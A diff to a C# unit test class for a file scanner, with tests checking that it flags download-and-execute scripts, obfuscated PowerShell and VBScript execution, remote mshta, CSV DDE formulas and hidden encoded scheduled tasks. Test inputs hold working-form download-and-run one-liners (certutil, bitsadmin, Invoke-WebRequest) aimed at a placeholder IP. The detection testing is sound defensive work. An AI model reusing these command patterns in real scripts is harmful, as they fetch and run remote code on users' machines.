@@ -11,6 +11,7 @@ public class ScriptDetectionTests
     [InlineData("update.bat", "@echo off\r\ncertutil -urlcache -split -f http://203.0.113.7/a.exe %TEMP%\\a.exe\r\nstart \"\" %TEMP%\\a.exe\r\n")]
     [InlineData("update2.ps1", "Invoke-WebRequest http://203.0.113.7/p/a.exe -OutFile $env:TEMP\\a.exe\r\n(New-Object -ComObject 'WScript.Shell').Run(\"$env:TEMP\\a.exe\")\r\n")]
     [InlineData("update3.bat", "@echo off\r\ncertutil -urlcache -split -f http://203.0.113.7/a.exe delete.exe\r\nstart \"\" delete.exe\r\n")]
+    [InlineData("fetch.cmd", "@echo off\r\nbitsadmin /transfer j /download /priority high http://203.0.113.7/p/a.exe %PUBLIC%\\a.exe\r\n%PUBLIC%\\a.exe\r\n")]
     [InlineData("update.vbs", "Set x = CreateObject(\"MSXML2.XMLHTTP\")\r\nx.Open \"GET\", \"http://203.0.113.7/a.exe\", False\r\nx.Send\r\nSet st = CreateObject(\"ADODB.Stream\")\r\nst.SaveToFile \"C:\\Users\\Public\\a.exe\", 2\r\nCreateObject(\"WScript.Shell\").Run \"C:\\Users\\Public\\a.exe\"\r\n")]
     public void Inspect_ScriptThatDownloadsAndRuns_IsNotAllowed(string name, string content)
     {
@@ -18,6 +19,22 @@ public class ScriptDetectionTests
 
         Assert.Contains("Script.DownloadExecute", assessment.Codes);
         Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_BatchRunningDownloadToQuotedPath_IsDownloadExecute()
+    {
+        var analysis = InspectText("fetch.cmd", "@echo off\r\nbitsadmin /transfer j /download http://203.0.113.7/p/a.exe \"C:\\Public Files\\a.exe\"\r\n\"C:\\Public Files\\a.exe\" /quiet\r\n");
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_BatchRunningAnotherFileWithSamePrefix_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("fetch.cmd", "@echo off\r\nbitsadmin /transfer j /download http://203.0.113.7/p/a.exe %PUBLIC%\\a.exe\r\n%PUBLIC%\\a.exe.old\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
     }
 
     [Fact]
@@ -106,6 +123,176 @@ public class ScriptDetectionTests
         var analysis = InspectText("Module.xml", "<?xml version=\"1.0\"?>\r\n<doc><member name=\"M:Scan\"><summary>Flags scripts that call Invoke-WebRequest and pipe the result to Invoke-Expression, or use Start-Process.</summary></member></doc>\r\n");
 
         Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Theory]
+    [InlineData("char-join.ps1", "$c = [char[]](73,69,88) -join ''\r\n& $c ('Write-Host hi')\r\n")]
+    [InlineData("reversed.ps1", "$s = 'tsoH-etirW'[-1..-10] -join ''\r\n& $s 'x'\r\n")]
+    [InlineData("hello.vbs", "Execute(Chr(77) & Chr(115) & Chr(103) & Chr(66) & Chr(111) & Chr(120) & Chr(32) & Chr(49))\r\n")]
+    [InlineData("hello2.vbs", "s = Chr(77) & Chr(115) & Chr(103) & Chr(66) & Chr(111) & Chr(120)\r\nExecuteGlobal s & \" 1\"\r\n")]
+    [InlineData("one-line.ps1", "$c = [char[]](73,69,88) -join ''; & $c 'Write-Host hi'\r\n")]
+    [InlineData("trimmed.ps1", "$s = [char[]](73,69,88) -join ''\r\n$s = $s.Trim()\r\n& $s 'Write-Host hi'\r\n")]
+    [InlineData("build.log", "param([string]$x)\r\n$c = [char[]](73,69,88) -join ''\r\n& $c ('Write-Host hi')\r\n")]
+    [InlineData("derived-one-line.ps1", "$a = [char[]](73,69,88) -join ''\r\n$b = $a.Trim(); & $b 'Write-Host hi'\r\n")]
+    [InlineData("apostrophe.ps1", "$a = [char[]](119,104,111,97,109,105) -join ''\r\n$b = \"# it's fine`n$a\"\r\niex $b\r\n")]
+    [InlineData("block.ps1", "$a = [char[]](119,104,111,97,109,105) -join ''\r\nif ($true) { iex \"$a\" }\r\n")]
+    [InlineData("quoted-call.ps1", "$a = [char[]](119,104,111,97,109,105) -join ''\r\n& \"$a\"\r\n")]
+    [InlineData("xor.ps1", "$k=0x5A;$b=[Convert]::FromBase64String('ExMT');$d=$b|%{$_ -bxor $k};[Text.Encoding]::ASCII.GetString($d)|iex\r\n")]
+    public void Inspect_ScriptThatRunsAnAssembledCommand_IsNotAllowed(string name, string content)
+    {
+        var assessment = InspectText(name, content).Assessment!;
+
+        Assert.Contains("Script.ObfuscatedExecution", assessment.Codes);
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Theory]
+    [InlineData("reassigned.ps1", "$s = [char[]](65,66,67) -join ''\r\n$s = 'Write-Host'\r\n& $s hi\r\n")]
+    [InlineData("label.vbs", "s = Chr(65) & Chr(66) & Chr(67)\r\nx = \"prefix\" & s\r\nWScript.Echo x\r\n")]
+    [InlineData("quoted-iex.ps1", "$a = [char[]](73,69,88) -join ''\r\nWrite-Output $a 'iex'\r\n")]
+    [InlineData("print.ps1", "$c = 'Write-Output'\r\n$c = & $c ([char[]](65,66,67) -join '')\r\n")]
+    [InlineData("comment.ps1", "$s = [char[]](73,69,88) -join ''\r\n$next = 'Write-Host' # $s\r\n& $next hi\r\n")]
+    public void Inspect_AssembledStringThatIsNotRun_IsNotObfuscatedExecution(string name, string content)
+    {
+        var assessment = InspectText(name, content).Assessment!;
+
+        Assert.DoesNotContain("Script.ObfuscatedExecution", assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ScriptCopyingAssembledStringToManyNames_FinishesQuickly()
+    {
+        var script = new StringBuilder("$s = [char[]](73,69,88) -join ''\r\n");
+        for (int i = 0; i < 40000; i++) script.Append("$v").Append(i).Append("=$s\r\n");
+        var timer = System.Diagnostics.Stopwatch.StartNew();
+
+        InspectText("copies.ps1", script.ToString());
+
+        Assert.True(timer.Elapsed < TimeSpan.FromSeconds(20), timer.Elapsed.ToString());
+    }
+
+    [Fact]
+    public void Inspect_ModuleUsingCharacterArraysAndReverse_IsNotObfuscatedExecution()
+    {
+        var assessment = InspectText("Loader.psm1", "$name = $Path.TrimStart([char[]]@('\\\\', '/'))\r\n$items = @(Get-ChildItem); [Array]::Reverse($items)\r\n& $Command @Arguments\r\n").Assessment!;
+
+        Assert.DoesNotContain("Script.ObfuscatedExecution", assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_RandomPasswordFromCharacterCodes_IsAllowed()
+    {
+        var assessment = InspectText("New-Password.ps1", "param([int]$Length = 16)\r\n$chars = [char[]](65..90) + [char[]](97..122)\r\n-join ($chars | Get-Random -Count $Length)\r\n").Assessment!;
+
+        Assert.DoesNotContain("Script.ObfuscatedExecution", assessment.Codes);
+        Assert.Equal(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_BatchRunningRemoteHta_IsNotAllowed()
+    {
+        var assessment = InspectText("open.bat", "@echo off\r\nmshta http://203.0.113.7/p/x.hta\r\n").Assessment!;
+
+        Assert.Contains("Script.MshtaRemote", assessment.Codes);
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Theory]
+    [InlineData("[InternetShortcut]\r\nURL=http://203.0.113.7/p/a.hta\r\n", "Shortcut.DangerousTarget")]
+    [InlineData("[InternetShortcut]\r\nURL=file://203.0.113.7/share/setup.exe\r\n", "Shortcut.DangerousTarget")]
+    [InlineData("[InternetShortcut]\r\nURL=https://example.com/\r\nIconFile=\\\\203.0.113.7\\share\\icon.ico\r\nIconIndex=0\r\n", "Shortcut.RemoteIcon")]
+    public void Inspect_InternetShortcutToProgramOrShare_IsNotAllowed(string content, string code)
+    {
+        var assessment = InspectText("Open me.url", content).Assessment!;
+
+        Assert.Contains(code, assessment.Codes);
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_InternetShortcutToWebPage_IsAllowed()
+    {
+        var assessment = InspectText("Docs.url", "[InternetShortcut]\r\nURL=https://example.com/docs/index.html\r\n").Assessment!;
+
+        Assert.DoesNotContain(assessment.Codes, code => code.StartsWith("Shortcut.", StringComparison.Ordinal));
+        Assert.Equal(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_CsvWithCommandFormula_IsNotAllowed()
+    {
+        var assessment = InspectText("contacts.csv", "Name,Note\r\nAnn,ok\r\nBob,\"=cmd|' /C notepad'!A0\"\r\n").Assessment!;
+
+        Assert.Contains("Csv.DdeFormula", assessment.Codes);
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_CsvWithFormulaTextInsideQuotedCell_IsNotCommandFormula()
+    {
+        var assessment = InspectText("notes.csv", "Name,Note\r\nBob,\"text,=cmd|' /C notepad'!A0\"\r\n").Assessment!;
+
+        Assert.DoesNotContain("Csv.DdeFormula", assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_CsvWithArithmeticFormulas_IsAllowed()
+    {
+        var assessment = InspectText("totals.csv", "Item,Qty,Total\r\nA,2,=B2*3\r\nB,-4,=SUM(B2:B3)\r\n").Assessment!;
+
+        Assert.DoesNotContain("Csv.DdeFormula", assessment.Codes);
+        Assert.Equal(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_ScheduledTaskRunningHiddenEncodedPowerShell_IsNotAllowed()
+    {
+        var assessment = InspectText("Updater.xml", "<?xml version=\"1.0\"?>\r\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\r\n<Triggers><LogonTrigger><Enabled>true</Enabled></LogonTrigger></Triggers>\r\n<Actions Context=\"Author\"><Exec><Command>powershell.exe</Command><Arguments>-W Hidden -Enc SQBFAFgA</Arguments></Exec></Actions>\r\n</Task>\r\n").Assessment!;
+
+        Assert.Contains("Task.ScriptLaunch", assessment.Codes);
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_ScheduledTaskActionWithId_IsJudged()
+    {
+        var assessment = InspectText("Updater.xml", "<?xml version=\"1.0\"?>\r\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\r\n<Actions Context=\"Author\"><Exec id=\"Action1\"><Command>powershell.exe</Command><Arguments>-W Hidden -Enc SQBFAFgA</Arguments></Exec></Actions>\r\n</Task>\r\n").Assessment!;
+
+        Assert.Contains("Task.ScriptLaunch", assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ScheduledTaskWithSeparateShellAndProxyActions_IsNotScriptLaunch()
+    {
+        var assessment = InspectText("Backup.xml", "<?xml version=\"1.0\"?>\r\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\r\n<Actions Context=\"Author\"><Exec><Command>cmd.exe</Command><Arguments>/c backup.exe</Arguments></Exec><Exec><Command>backup.exe</Command><Arguments>--proxy https://proxy.example.com</Arguments></Exec></Actions>\r\n</Task>\r\n").Assessment!;
+
+        Assert.DoesNotContain("Task.ScriptLaunch", assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ScheduledTaskRunningProgram_IsAllowed()
+    {
+        var assessment = InspectText("Backup.xml", "<?xml version=\"1.0\"?>\r\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\r\n<Actions Context=\"Author\"><Exec><Command>C:\\Program Files\\Contoso\\backup.exe</Command><Arguments>--daily</Arguments></Exec></Actions>\r\n</Task>\r\n").Assessment!;
+
+        Assert.DoesNotContain("Task.ScriptLaunch", assessment.Codes);
+        Assert.Equal(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    // A log that captured script text opens in a viewer; a program renamed to .txt is still a disguise.
+    [Fact]
+    public void Inspect_LogContainingScriptText_IsNotDisguised()
+    {
+        var analysis = InspectText("build.log", "function Get-BuildInfo {\r\n    param([string]$Path)\r\n    $items = Get-ChildItem -Path $Path -Recurse\r\n    foreach ($item in $items) { Write-Output $item.FullName }\r\n}\r\nGet-BuildInfo -Path $PSScriptRoot\r\n");
+
+        Assert.DoesNotContain("Type.DangerousMismatch", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ProgramNamedAsText_IsDisguised()
+    {
+        var analysis = InspectBytes("notes.txt", TestHelpers.CreateMinimalPe());
+
+        Assert.Contains("Type.DangerousMismatch", analysis.Assessment!.Codes);
     }
 
     [Fact]
